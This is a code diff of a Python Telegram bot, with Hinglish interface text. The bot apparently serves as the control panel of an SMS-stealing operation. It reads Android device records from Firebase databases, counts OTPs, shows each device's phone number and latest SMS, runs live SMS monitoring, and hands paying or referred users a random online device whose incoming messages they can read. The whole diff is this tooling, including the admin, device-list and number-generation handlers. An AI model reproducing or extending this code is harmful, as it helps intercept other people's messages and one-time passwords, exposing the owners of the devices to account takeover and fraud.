-                  data["users"][tgt_uid].get("name", tgt_uid))
-        try:
-            await q.answer(
-                f"{'🚫 Banned' if action=='ban' else '✅ Unbanned'}: {uname_}",
-                show_alert=True)
-        except Exception:
-            pass
-        users = data["users"]
-        rows = []
-        for uid_s, u in list(users.items())[:20]:
-            is_b   = u.get("banned", False)
-            uname_  = u.get("username") or u.get("name", "?")
-            label   = f"{'🔴' if is_b else '🟢'} {uname_} ({uid_s[-4:]})"
-            act     = "unban" if is_b else "ban"
-            rows.append([InlineKeyboardButton(label,
-                         callback_data=f"adm_ban_toggle:{uid_s}:{act}")])
-        rows.append([InlineKeyboardButton("◀️ Admin", callback_data="admin")])
-        await q.edit_message_text(
-            "🚫 <b>Ban / Unban Users</b>\n"
-            f"{'─'*28}\n"
-            "🟢 = Active   🔴 = Banned\n"
-            "<i>Naam pe tap karo ban/unban karne ke liye</i>",
-            parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup(rows))
-
-    # Admin: Maintenance toggle
-    elif cb == "adm_maintenance":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        current = data.get("maintenance", False)
-        data["maintenance"] = not current
-        save_data(data)
-        new_state = data["maintenance"]
-        state_txt = "🔴 ON — Users blocked" if new_state else "🟢 OFF — Bot running normally"
-        try:
-            await q.answer(f"Maintenance: {state_txt}", show_alert=True)
-        except Exception:
-            pass
-        active = sum(1 for s, u in data["users"].items() if has_access(int(s)))
-        rh = get_referral_hours()
-        maint_line = f"\n⚙️ <b>Maintenance: {'🔴 ON' if new_state else '🟢 OFF'}</b>" 
-        await q.edit_message_text(
-            f"👑 <b>Admin Panel</b>\n{'─'*28}\n"
-            f"🟢 Online : <code>{count_online()}</code>   📱 Total  : <code>{count_total()}</code>\n"
-            f"🔑 OTPs   : <code>{count_otps()}</code>     👥 Users  : <code>{len(data['users'])}</code>\n"
-            f"✅ Active : <code>{active}</code>            🔥 DBs    : <code>{len(data['firebase_configs'])}</code>\n"
-            f"🎁 Refer  : <code>{rh:.0f}h</code> per referral\n"
-            f"🕐 Refresh: <code>{last_refresh}</code>"
-            + maint_line,
-            reply_markup=kb_admin(), parse_mode="HTML")
-
-    elif cb == "noop":
-        pass
-
-# ─── Text handler ─────────────────────────────────────────────────────────────
-async def text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid  = update.effective_user.id
-    nm   = update.effective_user.first_name or "User"
-    text = update.message.text.strip()
-    ud   = ctx.user_data
-
-    if text.startswith("/") and not (text == "/skip" and ud.get("fb_step") == "api_key"):
-        return
-
-    # ── Key entry ──────────────────────────────────────────────────────────
-    if ud.get("waiting_key"):
-        correct = get_key(uid)
-        if text.upper() != correct.upper():
-            await update.message.reply_text(
-                f"❌ <b>Galat Key!</b>\n\nSahi key copy karke send karo:\n\n<code>{correct}</code>",
-                parse_mode="HTML")
-            return
-        ud.pop("waiting_key")
-        data["users"][str(uid)]["key_verified"] = True
-        save_data(data)
-        if not device_cache: await refresh_all()
-        await update.message.reply_text(
-            f"✅ <b>Key Verified!</b> Panel khul gaya 🎉\n"
-            f"{'━'*28}\n\n"
-            + txt_welcome_panel(nm, uid),
-            reply_markup=kb_main(uid), parse_mode="HTML")
-        return
-
-    # ── Firebase bulk add ────────────────────────────────────────────────────
-    if ud.get("fb_step") == "bulk":
-        if not is_admin(uid):
-            ud.pop("fb_step", None); return
-        ud.pop("fb_step")
-        # Extract all URLs from the message (any line format)
-        raw_found = re.findall(
-            r"https?://[a-zA-Z0-9\-]+(?:-default-rtdb)?\.firebaseio\.com(?:/[^\s]*)?",
-            text)
-        # Also try lines that might be missing https://
-        for line in text.splitlines():
-            line = line.strip()
-            if "firebaseio.com" in line and not line.startswith("http"):
-                candidate = "https://" + line
-                if re.match(r"https://[a-zA-Z0-9\-].*\.firebaseio\.com", candidate):
-                    raw_found.append(candidate)
-        # Normalize all URLs (remove trailing slashes, deduplicate)
-        seen_in_batch: set = set()
-        existing_urls = {c["url"].rstrip("/") for c in data["firebase_configs"]}
-        added, skipped, invalid = [], [], 0
-        for raw_url in raw_found:
-            clean_url = raw_url.rstrip("/")
-            if clean_url in seen_in_batch:
-                continue  # duplicate within this batch
-            seen_in_batch.add(clean_url)
-            if clean_url in existing_urls:
-                skipped.append(clean_url)
-                continue
-            used_labels = {c["label"] for c in data["firebase_configs"]}
-            n = len(data["firebase_configs"]) + 1
-            while f"Firebase {n}" in used_labels:
-                n += 1
-            label = f"Firebase {n}"
-            data["firebase_configs"].append({"url": clean_url, "label": label, "key": ""})
-            existing_urls.add(clean_url)
-            added.append((label, clean_url))
-        if added or skipped:
-            save_data(data)
-        # Immediately refresh all newly added Firebase DBs in background
-        for lbl, url in added:
-            new_cfg = next((c for c in data["firebase_configs"] if c["url"] == url), None)
-            if new_cfg:
-                asyncio.create_task(refresh_clients_only(new_cfg))
-        # Build summary
-        total_processed = len(seen_in_batch) + invalid
-        lines = [
-            f"📦 <b>Bulk Firebase — Result</b>",
-            f"{'─'*28}",
-            f"📊 Processed : <b>{total_processed}</b>",
-            f"✅ Added     : <b>{len(added)}</b>",
-            f"♻️ Duplicate : <b>{len(skipped)}</b>",
-            f"❌ Invalid   : <b>{invalid}</b>",
-            f"{'─'*28}",
-        ]
-        if added:
-            lines.append(f"\n<b>✅ Added ({len(added)}):</b>")
-            for lbl, url in added[:20]:  # show max 20
-                lines.append(f"  • <b>{lbl}</b>")
-            if len(added) > 20:
-                lines.append(f"  <i>...aur {len(added)-20} zyada</i>")
-        if skipped:
-            lines.append(f"\n<b>♻️ Already Exist ({len(skipped)}):</b>")
-            for url in skipped[:10]:
-                lines.append(f"  • <code>{url[:50]}</code>")
-            if len(skipped) > 10:
-                lines.append(f"  <i>...aur {len(skipped)-10} zyada</i>")
-        if not added and not skipped:
-            lines.append(
-                "\n❌ <b>Koi valid Firebase URL nahi mila.</b>\n"
-                "<i>https://...firebaseio.com format mein paste karo.</i>")
-        else:
-            lines.append(f"\n⏳ <i>Naye databases sync ho rahe hain...</i>")
-        await update.message.reply_text(
-            "\n".join(lines), parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("🔥 Firebase List", callback_data="adm_firebase"),
-                InlineKeyboardButton("👑 Admin",         callback_data="admin"),
-            ]])); return
-
-    # ── Firebase add — URL ───────────────────────────────────────────────────
-    if ud.get("fb_step") == "url":
-        if not is_admin(uid):
-            ud.pop("fb_step", None); return
-        raw = text.strip().rstrip("/")
-        # Normalize: accept both with and without https://
-        if not raw.startswith("http"):
-            raw = "https://" + raw
-        # Validate it is a Firebase RTDB URL
-        if "firebaseio.com" not in raw:
-            await update.message.reply_text(
-                "❌ <b>Invalid URL!</b>\n\n"
-                "Sirf Firebase Realtime DB URLs accepted hain.\n\n"
-                "<b>Sahi format:</b>\n"
-                "<code>https://your-project-default-rtdb.firebaseio.com</code>\n\n"
-                "Dobara sahi URL bhejo ya /cancel likhke chhod do.",
-                parse_mode="HTML")
-            return
-        # Duplicate check
-        existing_norm = {c["url"].rstrip("/") for c in data["firebase_configs"]}
-        if raw in existing_norm:
-            await update.message.reply_text(
-                "⚠️ <b>Yeh Firebase pehle se exist karta hai!</b>\n\n"
-                "Alag URL bhejo ya Firebase panel mein wapas jao.",
-                parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup([[
-                    InlineKeyboardButton("🔥 Firebase List", callback_data="adm_firebase")
-                ]]))
-            ud.pop("fb_step", None)
-            return
-        ud["fb_url"]  = raw
-        ud["fb_step"] = "api_key"
-        await update.message.reply_text(
-            "✅ <b>URL Valid!</b>\n\n"
-            "🔥 <b>Add Firebase — Step 2/2</b>\n\n"
-            "🔑 <b>Firebase API Key bhejo:</b>\n"
-            "<i>Database secret ya Web API key</i>\n\n"
-            "ℹ️ Agar tumhara Firebase <b>Public</b> hai (koi key nahi chahiye)\n"
-            "toh <code>/skip</code> bhejo.",
-            parse_mode="HTML"); return
-
-    # ── Firebase add — API Key ───────────────────────────────────────────────
-    if ud.get("fb_step") == "api_key":
-        if not is_admin(uid):
-            ud.pop("fb_step", None); return
-        api_key = "" if text.strip() == "/skip" else text.strip()
-        ud["fb_api_key"] = api_key
-        ud["fb_step"]    = "label"
-        skipped_txt = " (Public DB — key skip kiya)" if not api_key else ""
-        await update.message.reply_text(
-            f"✅ <b>API Key {'Skip!' if not api_key else 'Saved!'}</b>{skipped_txt}\n\n"
-            "🔥 <b>Almost done!</b>\n\n"
-            "📝 <b>Ab iska naam/label do:</b>\n"
-            "<i>Example: Main DB, Client 2, Backup</i>",
-            parse_mode="HTML"); return
-
-    # ── Firebase add — Label (with connectivity validation) ───────────────────
-    if ud.get("fb_step") == "label":
-        if not is_admin(uid):
-            ud.pop("fb_step", None); return
-        new_url = ud.pop("fb_url", "")
-        api_key = ud.pop("fb_api_key", "")
-        ud.pop("fb_step")
-        label = text.strip()[:30] or "Firebase DB"
-        # Final duplicate check (in case another was added between steps)
-        existing_norm = {c["url"].rstrip("/") for c in data["firebase_configs"]}
-        if new_url in existing_norm:
-            await update.message.reply_text(
-                "⚠️ <b>Yeh Firebase pehle se exist karta hai!</b>",
-                parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup([[
-                    InlineKeyboardButton("🔥 Firebase List", callback_data="adm_firebase")
-                ]])); return
-        # Test connectivity before saving
-        wait_msg = await update.message.reply_text(
-            "⏳ <b>Firebase check ho raha hai...</b>",
-            parse_mode="HTML")
-        test_cfg = {"url": new_url, "label": label, "key": api_key}
-        try:
-            clients = await fb_get(new_url, "clients", api_key)
-            conn_ok = isinstance(clients, dict)
-            if clients is None:
-                # None typically means auth error or unreachable
-                conn_ok = False
-                conn_note = "⚠️ URL unreachable ya auth fail. Public DB ho toh bhi add kar diya gaya."
-            elif not clients:
-                conn_ok = True
-                conn_note = "ℹ️ Connected — abhi koi client data nahi hai."
+    def convert_plain(value: str) -> str:
+        converted = []
+        for char in value.replace("*", ""):
+            code = ord(char)
+            if "A" <= char <= "Z":
+                converted.append(chr(0x1D5D4 + (code - ord("A"))))
+            elif "a" <= char <= "z":
+                converted.append(chr(0x1D5EE + (code - ord("a"))))
+            elif "0" <= char <= "9":
+                converted.append(chr(0x1D7EC + (code - ord("0"))))
             else:
-                conn_ok = True
-                conn_note = f"✅ Connected — <b>{len(clients)}</b> entries mili."
-        except Exception as e:
-            conn_ok = False
-            conn_note = f"⚠️ Connection test failed: <i>{str(e)[:80]}</i>"
-            logger.warning(f"Firebase connectivity test [{label}]: {e}")
-        # Save regardless (admin may want to add even if currently unreachable)
-        new_cfg = {"url": new_url, "label": label, "key": api_key}
-        data["firebase_configs"].append(new_cfg)
-        save_data(data)
-        if conn_ok:
-            fb_conn_status[label] = "ok"
-            asyncio.create_task(refresh_clients_only(new_cfg))
+                converted.append(char)
+        return html_escape("".join(converted), quote=False)
+
+    pieces = []
+    cursor = 0
+    pattern = re.compile(
+        r"(?P<html_code><code>(?P<html_inner>.*?)</code>)|(?P<bt>`(?P<bt_inner>[^`]+)`)",
+        re.DOTALL | re.IGNORECASE,
+    )
+    for match in pattern.finditer(raw):
+        pieces.append(convert_plain(raw[cursor:match.start()]))
+        if match.group("html_code"):
+            inner = match.group("html_inner")
+            pieces.append(f"<code>{html_escape(inner, quote=False)}</code>")
         else:
-            fb_conn_status[label] = "error"
-        key_status = "🔑 Key set" if api_key else "🌐 Public"
-        on_c  = _fb_online_count(label)
-        tot_c = _fb_total_count(label)
+            pieces.append(f"<code>{html_escape(match.group('bt_inner'), quote=False)}</code>")
+        cursor = match.end()
+    pieces.append(convert_plain(raw[cursor:]))
+    return f"<blockquote>{''.join(pieces)}</blockquote>"
+
+
+def styled_button(text: str, callback_data: str, style: str = None,
+                  icon_custom_emoji_id: str = None):
+    kwargs = {"callback_data": callback_data}
+    if style:
+        kwargs["api_kwargs"] = {"style": style}
+        if icon_custom_emoji_id:
+            kwargs["api_kwargs"]["icon_custom_emoji_id"] = icon_custom_emoji_id
+    try:
+        return InlineKeyboardButton(text, **kwargs)
+    except TypeError:
+        return InlineKeyboardButton(text, callback_data=callback_data)
+
+
+# ============================================================
+# TIME FORMATTER
+# ============================================================
+def _format_time(ts_key) -> str:
+    if not ts_key:
+        return "Unknown"
+    try:
+        s = str(ts_key).strip()
+        if re.fullmatch(r'\d+', s):
+            n = int(s)
+            if n > 10**12:
+                n = n // 1000
+            elif n < 10**9:
+                return s
+            dt = datetime.fromtimestamp(n)
+            return dt.strftime("%d-%m-%Y | %I:%M:%S %p")
+        return s
+    except Exception:
+        return str(ts_key)
+
+
+# ============================================================
+# ADMIN KEYBOARDS
+# ============================================================
+def admin_panel_kb():
+    maintenance_label = "🟢 TURN BOT ON" if maintenance_mode else "🔴 TURN BOT OFF"
+    captcha_label = "🔐 CAPTCHA ON" if captcha_enabled else "🔓 CAPTCHA OFF"
+    return InlineKeyboardMarkup([
+        [styled_button("➕ ADD FIREBASE", "admin_add_firebase", "success")],
+        [styled_button("📋 MANAGE FIREBASES", "admin_manage_fb", "primary")],
+        [styled_button("📊 BOT STATISTICS", "admin_stats", "primary")],
+        [styled_button("🎁 GIFT ACCESS", "admin_gift_access", "success")],
+        [styled_button("📢 BROADCAST", "admin_broadcast", "success")],
+        [styled_button(maintenance_label, "admin_toggle_maintenance", "danger")],
+        [styled_button(captcha_label, "admin_toggle_captcha", "primary")],
+        [styled_button("➕ ADD FORCE JOIN CHANNEL", "admin_add_channel", "success")],
+        [styled_button("📋 FORCE JOIN CHANNELS", "admin_channels", "primary")],
+    ])
+
+
+def admin_gift_kb():
+    return InlineKeyboardMarkup([
+        [styled_button("👤 GIFT SINGLE USER", "admin_gift_single", "primary")],
+        [styled_button("👥 GIFT ALL USERS", "admin_gift_all", "success")],
+        [styled_button("🔙 ADMIN PANEL", "admin_back", "danger")],
+    ])
+
+
+def admin_firebases_kb():
+    rows = []
+    if not global_fb_list:
+        rows.append([styled_button("➕ ADD FIREBASE", "admin_add_firebase", "success")])
+    else:
+        for i, (url, tag) in enumerate(global_fb_list):
+            rows.append([styled_button(f"🔥 {tag}", f"admin_fb_info:{i}", "primary")])
+            rows.append([
+                styled_button("🔄 REFRESH", f"admin_fb_refresh:{i}", "success"),
+                styled_button("🗑 DELETE", f"admin_fb_delete:{i}", "danger"),
+            ])
+        if len(global_fb_list) < MAX_FIREBASES:
+            rows.append([styled_button("➕ ADD FIREBASE", "admin_add_firebase", "success")])
+    rows.append([styled_button("🔙 ADMIN PANEL", "admin_back", "danger")])
+    return InlineKeyboardMarkup(rows)
+
+
+def admin_back_kb():
+    return InlineKeyboardMarkup([
+        [styled_button("🔙 ADMIN PANEL", "admin_back", "danger")]])
+
+
+def admin_channels_kb():
+    rows = []
+    for index, channel in enumerate(REQUIRED_CHANNELS):
+        rows.append([styled_button(
+            f"🗑 REMOVE {channel.get('label', channel.get('id', '?'))[:35]}",
+            f"admin_remove_channel:{index}", "danger")])
+    rows.append([styled_button("➕ ADD CHANNEL", "admin_add_channel", "success")])
+    rows.append([styled_button("🔙 ADMIN PANEL", "admin_back", "primary")])
+    return InlineKeyboardMarkup(rows)
+
+
+DEVICES_PER_PAGE = 6
+
+
+def device_list_kb(devices: Dict[str, dict], mode: str = "online", page: int = 0):
+    items = list(devices.items())[:80]
+    total_pages = max(1, (len(items) + DEVICES_PER_PAGE - 1) // DEVICES_PER_PAGE)
+    page = max(0, min(page, total_pages - 1))
+    start = page * DEVICES_PER_PAGE
+    page_items = items[start:start + DEVICES_PER_PAGE]
+    rows = []
+    for cid, info in page_items:
+        phone = str(info.get("phone") or "").strip()
+        label = f"🟢 {cid}"
+        if phone and phone not in ("—", "N/A"):
+            label += f"  |  {phone}"
+        rows.append([styled_button(label[:60], f"dev:{cid}", "success")])
+    nav = []
+    if page > 0:
+        nav.append(styled_button("◀️ PREV", f"devpage:{page-1}", "primary"))
+    nav.append(styled_button(f"📄 {page+1}/{total_pages}", "noop"))
+    if page < total_pages - 1:
+        nav.append(styled_button("NEXT ▶️", f"devpage:{page+1}", "primary"))
+    rows.append(nav)
+    rows.append([styled_button("🔄 REFRESH", "scan_active", "primary")])
+    rows.append([styled_button("🔙 BACK", "menu_back", "danger")])
+    return InlineKeyboardMarkup(rows)
+
+
+def device_actions_kb(device_id: str, mode: str = "online"):
+    return InlineKeyboardMarkup([
+        [styled_button("📩 LAST 5 SMS", f"sms:{device_id}", "primary")],
+        [styled_button("🎲 GENERATE AGAIN", "generate_number", "success")],
+        [styled_button("🔙 BACK TO DEVICE LIST", "device_list", "danger")],
+    ])
+
+
+def sms_view_kb(device_id: str, mode: str = "online"):
+    return InlineKeyboardMarkup([
+        [styled_button("🔄 REFRESH", f"sms_refresh:{device_id}", "primary")],
+        [styled_button("🎲 GENERATE AGAIN", "generate_number", "success")],
+        [styled_button("🔙 BACK TO DEVICE", f"dev:{device_id}", "danger")],
+    ])
+
+
+def sms_monitor_kb(device_id: str):
+    return InlineKeyboardMarkup([
+        [styled_button("⛔ STOP SMS MONITOR", f"smsmon_stop:{device_id}", "danger")],
+        [styled_button("🔙 BACK TO DEVICE", f"dev:{device_id}", "primary")],
+    ])
+
+
+def manage_fb_kb(uid: int):
+    sess = user_sessions.get(uid, {})
+    fb_list = sess.get("fb_list", [])
+    rows = []
+    for i, (url, tag) in enumerate(fb_list):
+        short = fb_host_short(url)
+        rows.append([styled_button(f"{tag} — {short}", f"fbnoop:{i}", "primary")])
+        rows.append([
+            styled_button("👁 VIEW", f"scan_fb:{i}", "success"),
+            styled_button("🗑 DELETE", f"delete_fb:{i}", "danger"),
+        ])
+    if len(fb_list) < MAX_FIREBASES:
+        rows.append([styled_button("➕ ADD FIREBASE", "add_fb", "success")])
+    return InlineKeyboardMarkup(rows)
+
+
+def firebase_connected_kb(uid: int):
+    return InlineKeyboardMarkup([
+        [styled_button("🔎 SCAN ACTIVE", "scan_active", "success")],
+        [styled_button("🔗 MANAGE FIREBASE", "manage_firebase", "primary")],
+    ])
+
+
+# ============================================================
+# ADMIN PANEL LIVE
+# ============================================================
+def _seconds_until_next_refresh() -> int:
+    elapsed = time.monotonic() - _last_refresh_time
+    remaining = ADMIN_DEVICE_REFRESH_INTERVAL - elapsed
+    return max(0, int(remaining))
+
+
+def _build_admin_fb_text() -> str:
+    if not global_fb_list:
+        return ("📋 *Manage Firebases*\n\n"
+                "Abhi koi Firebase add nahi hai.\n"
+                "➕ ADD FIREBASE se URL add karo.")
+    lines = ["📋 *Manage Firebases*\n"]
+    per_fb = global_device_cache.get("per_fb", {}) or {}
+    for url, tag in global_fb_list:
+        counts = per_fb.get(tag) or {}
+        online = int(counts.get("online", 0))
+        offline = int(counts.get("offline", 0))
+        lines.append(f"*{tag}*\n   🟢 {online}  |  🔴 {offline}  |  📊 {online + offline}")
+    lines.append(f"\nTotal panels: {len(global_fb_list)}/{MAX_FIREBASES}")
+    lines.append(f"Cache: `{global_device_cache.get('updated_at') or 'not loaded'}`")
+    remaining = _seconds_until_next_refresh()
+    mins, secs = divmod(remaining, 60)
+    lines.append(f"\n⏳ Next auto-refresh in: *{mins}:{secs:02d}*")
+    lines.append("🔄 REFRESH se abhi update karo.")
+    return "\n".join(lines)
+
+
+async def _admin_panel_live_loop(bot, uid: int, chat_id: int, message_id: int):
+    last_rendered = ""
+    try:
+        while True:
+            await asyncio.sleep(ADMIN_PANEL_EDIT_INTERVAL)
+            if uid not in admin_panel_live_tasks:
+                break
+            text = _build_admin_fb_text()
+            if text == last_rendered:
+                continue
+            try:
+                await bot.edit_message_text(
+                    chat_id=chat_id, message_id=message_id, text=text,
+                    parse_mode="Markdown", reply_markup=admin_firebases_kb())
+                last_rendered = text
+            except Exception as exc:
+                msg = str(exc).lower()
+                if "message is not modified" in msg:
+                    last_rendered = text
+                    continue
+                if "message to edit not found" in msg or "message can't be edited" in msg:
+                    break
+                logger.info("admin panel live edit failed: %s", exc)
+    except asyncio.CancelledError:
+        raise
+    except Exception as exc:
+        logger.error("admin panel live loop crashed: %s", exc)
+    finally:
+        admin_panel_live_tasks.pop(uid, None)
+
+
+def _stop_admin_panel_live_task(uid: int):
+    task = admin_panel_live_tasks.pop(uid, None)
+    if task and not task.done():
+        task.cancel()
+
+
+async def _start_admin_panel_live_task(bot, uid: int, chat_id: int, message_id: int):
+    _stop_admin_panel_live_task(uid)
+    task = asyncio.create_task(_admin_panel_live_loop(bot, uid, chat_id, message_id))
+    admin_panel_live_tasks[uid] = task
+
+
+# ============================================================
+# SESSION
+# ============================================================
+async def _ensure_session(uid: int):
+    sess = user_sessions.get(uid)
+    if not sess:
+        sess = {"fb_list": [], "active_fb_idx": 0, "devices": {},
+                "current_device": "", "mode": "online",
+                "awaiting_fb_add": False, "device_page": 0}
+        user_sessions[uid] = sess
+    return sess
+
+
+async def _show_cached_device_list(q, sess):
+    devices = sess.get("devices", {})
+    page = int(sess.get("device_page", 0) or 0)
+    items = list(devices.items())[:80]
+    total_pages = max(1, (len(items) + DEVICES_PER_PAGE - 1) // DEVICES_PER_PAGE)
+    page = max(0, min(page, total_pages - 1))
+    sess["device_page"] = page
+    online_count = sess.get("online_count", 0)
+    offline_count = sess.get("offline_count", 0)
+    total_count = sess.get("total_count", online_count + offline_count)
+    await q.edit_message_text(
+        f"📞 *DEVICES INFO*\n\n"
+        f"🟢 ONLINE : {online_count}\n"
+        f"🔴 OFFLINE : {offline_count}\n"
+        f"📊 TOTAL : {total_count}\n"
+        f"🔗 Firebase: {len(sess.get('fb_list', []))}\n\n"
+        "Tap a device below.",
+        parse_mode="Markdown",
+        reply_markup=device_list_kb(devices, mode="online", page=page))
+
+
+# ============================================================
+# DEVICE VIEW BUILDER (reusable)
+# ============================================================
+def _build_device_view(device_id: str, info: dict):
+    """Return (text, reply_markup, mode) for a device info screen."""
+    tag = info.get("fb_tag", "?")
+    real_cid = info.get("real_cid", device_id)
+    raw = info.get("raw") or {}
+    phone = info.get("phone") or "N/A"
+    online = bool(info.get("online"))
+    network = raw.get("network") or raw.get("operator") or "—"
+    android = raw.get("android") or raw.get("androidVersion") or raw.get("os") or "—"
+    battery = raw.get("battery") or raw.get("batteryLevel") or "—"
+    if isinstance(battery, (int, float)):
+        battery = f"{int(battery)}%"
+    text = (f"📱 *{real_cid}*\n\n"
+            f"🌐 Firebase: `{tag}`\n"
+            f"🆔 ID: `{real_cid}`\n"
+            f"📡 Status: {'🟢 ONLINE' if online else '🔴 OFFLINE'}\n"
+            f"📞 Phone: `{phone}`\n"
+            f"📶 Network: {network}\n"
+            f"🤖 Android: {android}\n"
+            f"🔋 Battery: {battery}")
+    mode = "online" if online else "offline"
+    return text, device_actions_kb(device_id, mode), mode
+
+
+async def _show_device_view(q, sess, device_id: str):
+    """Show device info screen, with fallback rebuild if info is missing."""
+    info = sess.get("devices", {}).get(device_id)
+    if not info:
+        parsed_tag, parsed_cid = _parse_prefixed(device_id)
+        fb_url = _find_fb_url_by_tag(q.from_user.id, parsed_tag)
+        if fb_url:
+            info = {
+                "fb_url": fb_url,
+                "fb_tag": parsed_tag,
+                "real_cid": parsed_cid,
+                "phone": "",
+                "online": True,
+                "raw": {},
+            }
+            sess.setdefault("devices", {})[device_id] = info
+        else:
+            await _safe_edit_callback_message(
+                q,
+                "❌ *Device not found.*\n\nPlease tap REFRESH.",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup([
+                    [InlineKeyboardButton("🔄 REFRESH", callback_data="scan_active")],
+                    [InlineKeyboardButton("🔙 BACK", callback_data="menu_back")],
+                ]))
+            return False
+    text, markup, mode = _build_device_view(device_id, info)
+    sess["current_device"] = device_id
+    sess["mode"] = mode
+    await _safe_edit_callback_message(q, text, parse_mode="Markdown",
+                                       reply_markup=markup)
+    return True
+
+
+# ============================================================
+# /start
+# ============================================================
+async def start_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    first_name = update.effective_user.first_name or "User"
+    username = update.effective_user.username or str(uid)
+
+    if uid not in known_users:
+        known_users.add(uid)
+        _save_user_ids()
+
+    _ensure_user_record(uid)
+    context.user_data.pop("force_join_captcha", None)
+    context.user_data.pop("force_join_verified", None)
+
+    # --- Referral ---
+    if update.message and update.message.text and " " in update.message.text:
+        parts = update.message.text.split(maxsplit=1)
+        if len(parts) > 1 and parts[1].startswith("ref_"):
+            try:
+                referrer_id = int(parts[1][4:])
+                result = await process_referral(referrer_id, uid)
+                if result["success"]:
+                    try:
+                        ref_msg = _bold_blockquote(
+                            "🎉 𝗥𝗘𝗙𝗘𝗥𝗥𝗔𝗟 𝗦𝗨𝗖𝗖𝗘𝗦𝗦\n\n"
+                            f"👤 @{username} 𝗝𝗢𝗜𝗡𝗘𝗗 𝗨𝗦𝗜𝗡𝗚 𝗬𝗢𝗨𝗥 𝗟𝗜𝗡𝗞\n\n"
+                            "⏳ +𝟯 𝗛𝗢𝗨𝗥𝗦 𝗔𝗖𝗖𝗘𝗦𝗦 𝗔𝗗𝗗𝗘𝗗\n"
+                            f"📊 𝗔𝗖𝗖𝗘𝗦𝗦 : {result.get('referrer_remaining', 'N/A')}")
+                        await context.bot.send_message(
+                            chat_id=referrer_id, text=ref_msg, parse_mode="HTML")
+                    except Exception as exc:
+                        logger.exception(
+                            f"[REFERRAL] notification failed: referrer={referrer_id}, err={exc}")
+            except (ValueError, TypeError):
+                pass
+
+    # --- Access check (force join + captcha + time) ---
+    if not await _require_access(update, context):
+        return
+
+    stop_sms_monitor(uid)
+    _stop_admin_panel_live_task(uid)
+    sess = await _ensure_session(uid)
+    sess["devices"] = {}
+    sess["current_device"] = ""
+    sess["mode"] = "online"
+    sess["awaiting_fb_add"] = False
+    context.user_data.pop("awaiting_url", None)
+    context.user_data.pop("awaiting_fb_add", None)
+
+    await _send_main_menu(context, update.effective_chat.id, first_name, uid)
+
+
+# ============================================================
+# GENERATE NUMBER
+# ============================================================
+async def _safe_edit_callback_message(q, text: str, *, parse_mode=None, reply_markup=None):
+    """Edit callback message whether it is a photo (caption) or a text message."""
+    msg = q.message
+    is_photo = bool(getattr(msg, "photo", None))
+    try:
+        if is_photo:
+            await q.edit_message_caption(
+                caption=text, parse_mode=parse_mode, reply_markup=reply_markup)
+        else:
+            await q.edit_message_text(
+                text, parse_mode=parse_mode, reply_markup=reply_markup)
+        return True
+    except Exception as e1:
+        err = str(e1).lower()
+        if "message is not modified" in err:
+            return True
         try:
-            await wait_msg.delete()
+            await msg.delete()
         except Exception:
             pass
-        await update.message.reply_text(
-            f"{'✅' if conn_ok else '⚠️'} <b>Firebase {'Added' if conn_ok else 'Added (with warning)'}!</b>\n\n"
-            f"📝 Label   : <b>{label}</b>\n"
-            f"🌐 URL     : <code>{new_url}</code>\n"
-            f"🔑 Auth    : {key_status}\n"
-            f"🟢 Online  : <code>{on_c}</code>\n"
-            f"📱 Total   : <code>{tot_c}</code>\n\n"
-            f"{conn_note}\n\n"
-            f"⏳ <i>Data auto-sync mein aa jaayega.</i>",
-            parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("🔥 Firebase List", callback_data="adm_firebase"),
-                InlineKeyboardButton("👑 Admin",         callback_data="admin"),
-            ]])); return
+        try:
+            await q.bot.send_message(
+                chat_id=msg.chat_id, text=text,
+                parse_mode=parse_mode, reply_markup=reply_markup)
+            return True
+        except Exception as e2:
+            logger.error("safe edit failed: %s | fallback: %s", e1, e2)
+            return False
 
-    # ── Admin: Add/Reduce Time ───────────────────────────────────────────────
-    if ud.get("awaiting_add_time") and is_admin(uid):
-        ud.pop("awaiting_add_time")
+
+async def generate_number_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    q = update.callback_query
+    await q.answer()
+    if not await _require_access(update, context, edit_target=q.message):
+        return
+    uid = q.from_user.id
+    chat_id = q.message.chat_id
+    sess = await _ensure_session(uid)
+
+    if not global_fb_list:
+        await _safe_edit_callback_message(
+            q,
+            "⚠️ *No numbers available right now.*\n\n"
+            "Admin ne abhi koi Firebase add nahi kiya.\n"
+            "Thodi der baad try karo.",
+            parse_mode="Markdown", reply_markup=connect_inline_kb())
+        return
+
+    await _safe_edit_callback_message(q, "⚡ Generating from ready devices...")
+    devices = dict(global_device_cache.get("devices") or {})
+    sess["fb_list"] = list(global_fb_list)
+
+    if not devices:
+        await _safe_edit_callback_message(
+            q,
+            "⚠️ *Abhi ready online number nahi hai.*\n\n"
+            "Admin device snapshot background me refresh ho raha hai.",
+            parse_mode="Markdown", reply_markup=connect_inline_kb())
+        return
+
+    device_id, info = random.choice(list(devices.items()))
+    sess["devices"] = {device_id: info}
+    sess["current_device"] = device_id
+    sess["mode"] = "online"
+
+    tag = info.get("fb_tag", "?")
+    real_cid = info.get("real_cid", device_id)
+    phone = info.get("phone") or "N/A"
+    raw = info.get("raw") or {}
+    network = raw.get("network") or raw.get("operator") or "—"
+    android = raw.get("android") or raw.get("androidVersion") or raw.get("os") or "—"
+    battery = raw.get("battery") or raw.get("batteryLevel") or "—"
+    if isinstance(battery, (int, float)):
+        battery = f"{int(battery)}%"
+
+    stop_sms_monitor(uid)
+
+    # Delete previous SMS messages
+    current_state = sms_monitor_state.get(uid)
+    if current_state:
+        message_ids = current_state.get("sent_message_ids", [])
+        if message_ids:
+            try:
+                for msg_id in message_ids:
+                    await context.bot.delete_message(chat_id=chat_id, message_id=msg_id)
+                    await asyncio.sleep(0.1)  # Small delay between deletes
+            except Exception as e:
+                logger.warning(f"could not delete old SMS messages: {e}")
+
+    baseline_fingerprints = set()
+    try:
+        baseline_pairs = await fetch_last_sms(info.get("fb_url", ""), real_cid, limit=50)
+        baseline_fingerprints = {
+            _msg_fingerprint(key, message) for key, message in baseline_pairs
+        }
